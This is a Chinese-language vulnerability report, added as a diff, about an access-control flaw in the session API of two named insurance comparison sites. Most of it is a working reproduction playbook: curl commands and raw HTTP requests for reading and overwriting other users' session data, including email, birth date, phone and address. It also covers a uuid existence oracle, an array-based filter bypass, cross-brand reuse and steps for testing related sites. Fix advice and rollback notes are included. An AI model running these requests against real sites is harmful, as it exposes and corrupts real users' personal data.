@@ -1,0 +1,316 @@
+# car-insurance / home-insurance.money.com  PUT /api/sessions/{uuid} 跨会话读写（IDOR）+ uuid 存在性 oracle + 类型混淆 + 跨白标可移植
+
+## 0. 结论
+`PUT /api/sessions/{uuid}` 存在两套互相独立的对象来源：
+- **授权判断**：路径 `{uuid}` 只与 `Cookie: session.uuid=<HS256 JWT>` 的 `payload.uuid` 比对，不一致 → `403 {"message":"Forbidden"}`；
+- **读写目标**：取请求体 `arrival.uuid`，与路径 / Cookie 无关，且无二次校验。
+
+=> 持任意匿名会话 B，用**自己**的 uuid 当路径通过校验，`body.arrival.uuid` 指向受害会话 A，即可同时得到三种能力：
+
+| 能力 | 请求体 | 结果 |
+|---|---|---|
+| 跨会话**写** | `arrival.uuid=U1` + `answers{...}` | 200，覆写 A 的 answers / arrival.attributes.jwt / leadidToken |
+| 跨会话**读（写代读）** | `arrival.uuid=U1`，**省略 answers** | 200，服务端保留 A 已存 answers 并**整包回显**（PII） |
+| **uuid 存在性 oracle** | `arrival.uuid=<待测 v7>`，省略 answers | 存在 → 974B 合并对象；不存在 → 95B 只含 body 自身，且不落库 |
+
+读方向之所以成立：该接口把「省略 answers」解释为**保留原值**，而不是清空，于是 PUT 的响应体成了回显通道，把 GET 侧 403 挡住的数据带了出来。响应是**合并视图**：既有 `answers` + 顶层 `attributes`（含归因 jwt、visitorUUID、ip、预填 phoneNumber 等，实测 42 键）一并回显。
+
+副作用：最小 body 会把目标的 `arrival.attributes` 整体清空（42 键 → 0 键），`answers` 保留。测试后必须用 A 的 cookie PUT 回基线全量 body 还原。
+
+同族：car-insurance.money.com（finding#417 写、#421 写代读+oracle、#423 类型混淆+跨白标）、home-insurance.money.com（finding#419 写 / #420 读+写升级 / #421 同机理 / #423 跨站读）两站同源同机理。
+
+## 1. 前置
+- 目标为 EverQuote/Ocelot 系保险比价前端（响应头 `x-opennext` / `x-cache`，或前端 bundle 出现 `ocelot.services.everquote.com`）。
+- 匿名 `GET /` 即下发 `Set-Cookie: session.uuid=<HS256 JWT>`，payload 仅 `{"uuid":"...","iat":...}`，**无 exp、无租户** → 可无限领取，无需账号。
+- 需要目标会话 uuid：UUIDv7，随机位约 74bit，**不可枚举**。验证时用两个自建匿名会话互打，不要遍历真实用户。
+- 本机有系统代理时所有请求加 `--noproxy '*'`；串行 ≥3s/发，避免风控。
+- 首页 `__NEXT_DATA__.props.pageProps.initialSession` 即完整会话对象，可直接作为 PUT 基线。
+
+## 2. 取两个匿名会话
+```bash
+# 会话 A（模拟受害侧）
+curl -sS --noproxy '*' -D hdrA.txt -o /dev/null https://<SITE>.money.com/
+grep -i 'set-cookie' hdrA.txt        # session.uuid=<JWT_A>
+
+# 会话 B（验证者侧）
+curl -sS --noproxy '*' -D hdrB.txt -o /dev/null https://<SITE>.money.com/
+grep -i 'set-cookie' hdrB.txt        # session.uuid=<JWT_B>
+
+# 解 JWT payload 拿 uuid
+python3 -c "import base64,json,sys;t=sys.argv[1].split('.')[1];print(json.loads(base64.urlsafe_b64decode(t+'='*(-len(t)%4))))" '<JWT>'
+# => {"uuid":"<U1|U2>","iat":...}
+```
+
+## 3. 基线：保存 A 的原始会话体（回滚用）
+```http
+GET /api/sessions/<U1> HTTP/2
+Host: <SITE>.money.com
+Cookie: session.uuid=<JWT_A>
+
+HTTP/2 200 application/json
+arrival.attributes.leadidToken = ""     # 原始值，事后必须回滚
+```
+
+## 4. 受害者侧先写入唯一探针（便于判定跨读）
+```http
+PUT /api/sessions/<U1> HTTP/2
+Host: home-insurance.money.com
+Cookie: session.uuid=<JWT_A>
+Content-Type: application/json
+
+<initialSession 全文>
+# answers 中增加：
+#   emailProbe<rand>     = victim-<rand>@example.com
+#   dateOfBirthProbe     = 1980-01-01
+#   phoneProbe           = 2125550199
+#   addressProbe         = 100 Main St, Boise, ID 83702
+# arrival.attributes.leadidToken = LEAD-A-<rand>
+
+HTTP/2 200   (约 2457B，回显写入值)
+```
+
+## 5. 阴性对照：路径 uuid 与 cookie 不一致 → 403
+```http
+PUT /api/sessions/<U1> HTTP/2
+Host: home-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<U1>"},"answers":{"x":1}}
+
+HTTP/2 403  {"message":"Forbidden"}
+```
+说明服务端**有**归属校验意图，只是校验对象选错了（校验路径，不校验 body）。
+
+## 6. 跨会话读（核心，写代读）：路径用自己的 U2，body 指向 U1，省略 answers
+```http
+PUT /api/sessions/<U2> HTTP/2
+Host: home-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<U1>"}}
+
+HTTP/2 200   (约 974B)
+{"answers":{ ...,
+   "emailProbe<rand>":"victim-<rand>@example.com",
+   "dateOfBirthProbe":"1980-01-01",
+   "phoneProbe":"2125550199",
+   "addressProbe":"100 Main St, Boise, ID 83702" },
+ "attributes":{ "jwt":"<JWT_A>", "visitorUUID":"...", "ip":"...", "phoneNumber":"+1..." },
+ "arrival":{"uuid":"<U1>"}}
+```
+一行请求即读出他人会话的全部问卷答案与顶层 attributes（实测 car-insurance 42 键 attributes + answers.firstDriverUUID/policyId；home-insurance 19 个 answers 键）。
+
+## 7. 跨会话写
+car-insurance 最小 body：
+```http
+PUT /api/sessions/<U2> HTTP/2
+Host: car-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<U1>","attributes":{"jwt":"<JWT_B>","leadidToken":"probe<rand>"}},"answers":{"zip":"99999"}}
+
+HTTP/2 200    # 324B
+{"uuid":"<U1>", "answers":{"zip":"99999"}, ...}
+```
+
+home-insurance 需要接近完整的会话体：
+```http
+PUT /api/sessions/<U2> HTTP/2
+Host: home-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{ ...A 的原始会话体...,
+  "arrival":{"uuid":"<U1>","attributes":{ ...原 attributes..., "leadidToken":"probe<rand>" }},
+  "answers":{"emailProbe<rand>":"attacker-<rand>@evil.example"} }
+
+HTTP/2 200    # 429B（仅 1 键时）/ 2481B（完整体）
+```
+
+响应里回显的 uuid 是 `<U1>`，不是路径上的 `<U2>` —— 这是「写入目标取 body」的直接证据。
+
+## 8. 确证写入落点
+```http
+GET /api/sessions/<U2> HTTP/2
+Cookie: session.uuid=<JWT_B>
+→ 404 {"message":"No session found with id: <U2>"}    # 没写到路径对象
+
+GET /api/sessions/<U1> HTTP/2
+Cookie: session.uuid=<JWT_A>
+→ 200
+  answers.zip                    = 99999              (原 94105)
+  answers 仅剩写入的 1 键                              # 跨写为整体替换
+  arrival.attributes.leadidToken = probe<rand>         (原 "")
+```
+
+## 9. 回滚（必做）
+用 JWT_A 对 `/api/sessions/<U1>` 再 PUT 一次第 3 步保存的原 body，回读确认 answers / attributes 全部恢复（实测 42 键 diff=0）。
+
+## 10. 判据与常见失败
+| 现象 | 含义 |
+|---|---|
+| 200 且响应 answers 含 U1 侧独有探针字段 | 跨会话**读**成立（PII 回显） |
+| 200 且响应 uuid == U1 + A 自己的凭据读到被改内容 | 跨会话**写**成立（两条都要满足） |
+| 403 Forbidden | 路径 uuid ≠ cookie JWT payload.uuid —— 必须把自己的 uuid 放路径 |
+| 404 No session found | body.arrival.uuid 与路径不一致，写入落到 body 指定对象；或目标对象确实不存在（用 §14 oracle 区分） |
+| 404 Session store upsert failed | body.arrival.uuid 传了 null 或对象（非字符串/非数组），服务端拒绝 upsert |
+| 401 | JWT 被改动/重签（HS256 验签正常） |
+| 400/422 | home-insurance 上 body 不完整，缺字段被校验挡下；改成提交 A 的完整原始体 |
+| 200 但只回显 arrival、无 answers（67~98B） | 目标 uuid 不存在（先跑 §14 oracle）；或 uuid 只是前缀/大小写/去连字符/带通配/错 1 位的变体（精确匹配不命中）；或该站版本已修「省略即保留」，改测显式 answers 是否仍可跨会话写 |
+
+## 11. 影响边界（勿夸大）
+- 已建立：跨会话**读 PII**（省略 answers 回显 answers + 顶层 attributes）+ 跨会话**写**（answers / arrival.attributes.jwt / leadidToken 整体替换）+ **uuid 存在性 oracle**（零凭据判定某个已知/猜到的 uuid 是否存在，不能枚举）+ **跨白标读取**（home-insurance 可读 car-insurance 的同 uuid 会话）。
+- 直接危害：用户邮箱/出生日期/电话/住址/归因标识泄露；lead 归因劫持、问卷数据污染、下游报价与合规记录失真；oracle 可把外部泄露的 uuid 列表批量验真。
+- 真实用户利用**依赖 uuid 泄露渠道**（下游 lead 令牌、合作方日志，或同站 cookie 注入以 `Domain=.money.com` 固定会话）。此为推断，未对真实用户验证。
+- uuid 可得性实测：`/api/arrivals` 对 arrivalID/zip/vertical 均返回同一 25616B 静态文档（md5 `f324ddd186`），不含会话 uuid；`identityLookup` 对合成身份返回 `no_match`；UUIDv7 随机位 74bit 不可枚举；GET 对非本会话路径恒 403，**GET 侧无存在性 oracle**；但 PUT 通道有体积型 oracle（§14）——注意区分「判存在」与「可枚举」。
+- 未建立：后台进入、任意用户数据批量导出、余额/提现/资金链路改写、私钥获取。
+
+## 12. 修复建议
+1. 读写对象一律以服务端从 Cookie JWT 解析出的 uuid 为准，忽略或强制校验 `body.arrival.uuid` 与之一致；
+2. PUT 视为全量更新时不保留未提交字段、响应只回显已授权会话自身状态；
+3. 授权层补上服务端会话存在性 + 归属校验，避免「路径校验通过即放行」的错位；
+4. 对 `arrival.uuid` 做严格类型校验（只接受匹配 UUID 正则的字符串，拒绝数组/对象/null）；
+5. 多品牌共用 session store 时按 `tenant/brand` 维度做键隔离或归属校验，禁止跨品牌对象引用；
+6. 对「目标对象不存在」与「存在」返回一致的响应形状/长度，消除 oracle；
+7. `session.uuid` 增加 HttpOnly / Secure / SameSite / exp，并轮换匿名会话；
+8. `/api/sessions/*` 增加速率限制与归属审计日志。
+
+## 13. 同族实测证据
+- car-insurance.money.com（finding#417，写）：403 阴性对照 → 200/324B 跨写 → GET 自己的路径 404 → GET U1 读到 poison 值 → 回滚成功。
+- home-insurance.money.com（finding#419，写）：403 阴性对照 → 200/2481B 跨写 leadidToken=probe → GET U1 读到 → 回滚成功。
+- home-insurance.money.com（finding#420，读+写升级）：A2=U_A2 先写入 4 个 PII 探针（200/2457B）；B2 用自己路径 PUT `{"arrival":{"uuid":"U_A2"}}`（无 answers）→ 200/1125B 回显 19 个 answers 含全部探针；B2 再 PUT 带 answers → 200/429B，A2 凭据 GET 回读已被替换为 1 键；阴性对照 B2 GET U_A2 → 403。全程仅 4 个自建匿名会话，串行 ≥3s/发。
+- finding#423（数组 + 跨白标）见 §17、§18。
+
+## 14. uuid 存在性 oracle（finding#421 新增）
+同一写通道，路径用自己 U2、Cookie JWT_B，body 只给 `arrival.uuid=<待测>`，省略 answers：
+
+```http
+PUT /api/sessions/<U2> HTTP/2
+Host: car-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<待测 v7>"}}
+```
+
+| 待测对象 | 响应 | 判读 |
+|---|---|---|
+| 存在 | 200 / ≈974B，返回合并后的既有对象（answers + attributes） | 该 uuid 真实存在 |
+| 不存在（合法 v7、未来时间戳） | 200 / ≈95B，仅 `{"arrival":{"attributes":{},"userExperience":{},"uuid":"<待测>"}}`，不落库（重复两次逐字节相同，无 upsert、无 404） | 该 uuid 不存在 |
+
+关键点：
+- 判据是**响应体积/是否带 answers+attributes**，不是状态码（两者都是 200）。
+- 必须 PUT **自己的路径** + body 指目标；直接 PUT 目标路径会因「路径 ≠ cookie uuid」而 403。
+- 只能用已知/猜到的 uuid 验真，**不能枚举**（v7 随机位 74bit）。
+- 副作用：无论存在与否，最小 body 都可能清空目标 `arrival.attributes`；对真实目标慎用，测试后回滚。
+
+## 15. finding#421 现场数据（2026-11-12）
+- 会话：A=`01a1cc06-a65f-734c-a487-40a2e184de4d`（基线 GET 38097B，arrival.attributes 42 键），B=`01a1cc06-b377-70df-a5e7-381760ed8608`。
+- 写代读（car-insurance）：B 路径 PUT `{"arrival":{"uuid":"<A>"}}` → 200 / 974B，响应回显 `answers.firstDriverUUID=01a1cc06-a6a9-74c9-b74d-90b02080a907`、`policyId=01a1cc06-a6a9-74c9-b74d-9ff83e3b4706`、`attributes.phoneNumber=+1888***1834`、`correlationId=<A>`、`experience=full-form`。
+- 副作用与恢复：随后 GET `<A>` 带 JWT_A → 200 / 36591B，answers identical=True，arrival.attributes 42 → 0；PUT 回基线 body 后回读 42 键 diff=0。
+- oracle 阴性：合法 v7 但不存在的 `01a26686-8b6a-7929-846a-ee72ee0623d5` → 200 / 95B，仅回 body 自身；重复两次逐字节相同。
+- oracle 阳性：同一请求指向存在的 A → 200 / 974B。
+- home-insurance 同法：200 / 974B，回显 `answers.firstDriverUUID=01a1cc08-5f38-770d-842a-8398b1b8e40a`、`attributes.phoneNumber=+1855***7494`。
+- 对照：随机路径 + 随机 body → 403 `{"message":"Forbidden"}`。
+
+## 16. 会话痕迹与安全
+- 全程只操作自建匿名会话，未读取、未修改任何真实用户会话。
+- 对真实目标做 oracle 探测会留下 PUT 记录且可能清空目标 attributes，需最小化并回滚。
+- 证据中不含任何可用凭据（JWT 已过期/已轮换，phoneNumber 已脱敏）。
+
+## 17. `body.arrival.uuid` 传 JSON 数组：类型混淆（finding#423，2026-11-12）
+
+### 17.1 现象
+在同一个读通道上，把 `arrival.uuid` 从字符串换成**单元素 JSON 数组**，服务端隐式把数组当字符串处理（toString / 直接拼进查询键），仍然命中目标对象，且照样 200 回显：
+
+```http
+PUT /api/sessions/<U_B> HTTP/2
+Host: car-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":["<U_A>"]}}
+
+HTTP/2 200   # 实测 957B
+{"answers":{ ..., "probe20680":"MARK-20680-a7f3", ... }, "arrival":{"uuid":...}}
+```
+
+- U_A=`01a1cc0f-f0cb-7370-af8f-fec131e7574c`（JWT_A 的 payload.uuid），U_B=`01a1cc10-9878-7164-8bc0-390f1d50930e`。
+- 先用 U_A 自己的凭据在该会话 `answers` 里写入唯一标记 `probe20680=MARK-20680-a7f3`（200/2505B），再用上面的数组形态跨读，响应里带出该标记。
+- 回滚 A 后复测同一数组请求：200/926B，仍回显 A 的 15 键 answers（含 `policyId=01a1cc0f-f127-77e0-bfb9-f991e6a571f1`）——排除了「空骨架偶发命中」。
+- 同法只给 uuid 前 31 字符 → 200/90B，仅 `{"arrival":{"attributes":{},"userExperience":{},"uuid":"<原样回显>"}}`，无 answers。
+
+### 17.2 类型矩阵（为什么是「类型混淆」而不是精确匹配漏洞）
+
+| `arrival.uuid` 形态 | 结果 |
+|---|---|
+| `"<U_A>"`（字符串） | 200，命中，回显 A 的 answers |
+| `["<U_A>"]`（单元素数组） | **200，命中，同等回显** ← 类型校验缺失 |
+| `null` | 404 `{"message":"Session store upsert failed"}` |
+| `{"uuid":"<U_A>"}`（对象） | 404 `{"message":"Session store upsert failed"}` |
+
+结论：该字段只做了「非空 + 可转成查询键」的宽松处理，单元素数组被隐式字符串化后与目标 uuid 等值；null/对象则在 upsert 层被拒。属于**服务端类型校验缺失（type confusion）**，而非新的对象来源。
+
+### 17.3 用法与边界
+- 用途：前置 WAF / 网关仅按 `"uuid":"<36位UUID>"` 字符串形态拦目标 uuid 时，数组形态可绕过；也可作为「该字段缺 typeof 校验」的直接证据写报告。
+- 限制：仍要求知道完整 uuid（74bit 不可枚举）；数组不会放大为批量读取。单独看本条为 **medium**，与 §6 的 IDOR 同一根因，合并后整体维持 high。
+- 副作用同 §0：省略 answers 的最小 body 会清空目标 `arrival.attributes`，测试后必须回滚。
+
+## 18. 跨白标共用 session store：uuid 跨品牌可移植（finding#423，2026-11-12）
+
+### 18.1 现象
+在 **home-insurance** 上匿名取一个自建会话（JWT_H / U_H），PUT 自己的路径，body.arrival.uuid 填 **car-insurance** 上创建的 U_A：
+
+```http
+PUT /api/sessions/<U_H> HTTP/2
+Host: home-insurance.money.com
+Cookie: session.uuid=<JWT_H>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<U_A_car>"}}
+
+HTTP/2 200   # 实测 993B
+# 响应 answers 含 car 侧写入的 probe20680=MARK-20680-a7f3
+```
+
+- U_H=`01a1cc12-505e-70a8-819f-261911e80093`。
+- 这说明 car-insurance 与 home-insurance **共用同一 session store**，键里没有品牌/租户维度，uuid 直接跨白标可移植。
+- 影响：任一品牌侧泄露的 uuid（cookie 可写 `Domain=.money.com`、合作方日志、下游 lead 令牌）可在另一品牌继续读写；也意味着单点修复需两站同时上线。
+
+### 18.2 快速判定（换目标时怎么验）
+1. 在站点 A 建匿名会话 U_A，用 A 的凭据写入唯一标记（如 `answers.crossProbe<rand>=MARK`），确认 200 回显。
+2. 在站点 B 建匿名会话（JWT_B / U_B），用 B 的路径 + B 的 cookie，body.arrival.uuid 填 U_A。
+3. 返回 200 且响应含该标记 → 共用 store、跨品牌可移植成立；返回 67~98B 空骨架 → B 侧 store 已隔离/uuid 不存在。
+4. 反向（B 写、A 读）再验一次更稳；全程只用自建匿名会话并回滚。
+
+### 18.3 适用面
+同属 EverQuote/Ocelot 系、且前端 bundle 引用同一 `ocelot.services.everquote.com` 网关的其它保险子站，可按同一方法横向验证（先取两站根域响应头 x-opennext / x-cache 判同族）。不同引擎/不同 session 后端的子站不要默认套用。
+
+## 19. 精确匹配与变体阴性（finding#423 矩阵，10 个变体）
+在 U_B 自己的路径上，body.arrival.uuid 依次换成以下形态，全部 **200、体积 67~98B**、响应仅 `{"arrival":{"attributes":{},"userExperience":{},"uuid":"<原样回显>"}}`，无 A 的 answers：
+
+- U_A 前 8 字符（`01a1cc0f`）
+- U_A 前 13 字符（`01a1cc0f-f0c`）
+- U_A + `%`（尾部通配）
+- `%` + U_A（头部通配）
+- U_A 全大写
+- 去掉连字符（32 位无 `-`）
+- U_A + 尾空格
+- U_A + 尾零宽字符（U+200B）
+- U_A 错 1 位（末位字符替换）
+- 以及 §17 的截断 31 字符
+
+=> 服务端对 `arrival.uuid` 做**精确、大小写敏感**的字符串匹配（数组则被隐式字符串化后参与同一比较），前缀/通配/大小写归一/去连字符/空白裁剪都不会命中。74bit 随机位门槛维持，**不可枚举**；§14 的 oracle 只能验真已知 uuid。
+
+## 20. finding#423 现场数据（2026-11-12）
+- 站点：car-insurance.money.com / home-insurance.money.com，经平台记录代理直连，串行 ≥2.6s，总请求约 28 发。
+- 会话：A=`01a1cc0f-f0cb-7370-af8f-fec131e7574c`（car 自建）、B=`01a1cc10-9878-7164-8bc0-390f1d50930e`（car 自建）、H=`01a1cc12-505e-70a8-819f-261911e80093`（home 自建）。
+- A 写入标记：PUT `/api/sessions/<A>` 200/2505B，`answers.probe20680=MARK-20680-a7f3`。
+- 数组跨读：PUT `/api/sessions/<B>`，body `{"arrival":{"uuid":["<A>"]}}` → 200/957B，含该标记；回滚后复测 200/926B，含 A 的 15 键 answers（policyId=01a1cc0f-f127-77e0-bfb9-f991e6a571f1）。
+- 跨白标：PUT `https://home-insurance.money.com/api/sessions/<H>`（Cookie JWJ_H 系笔误请按 JWT_H），body `{"arrival":{"uuid":"<A>"}}` → 200/993B，含 car 侧标记。
+- 阴性：null / 对象 → 404 `{"message":"Session store upsert failed"}`；10 个变体全部 200/67~98B 空骨架。
+- 回滚：A PUT 回 baseline → 200/2459B；GET 自验 200/37516B，probe20680 消失、leadidToken 恢复 `""`。
+- 产物：matrix.json、home_crossA.json、re_array.json、re_trunc31.json、rollbackA.json、verifyA.json。
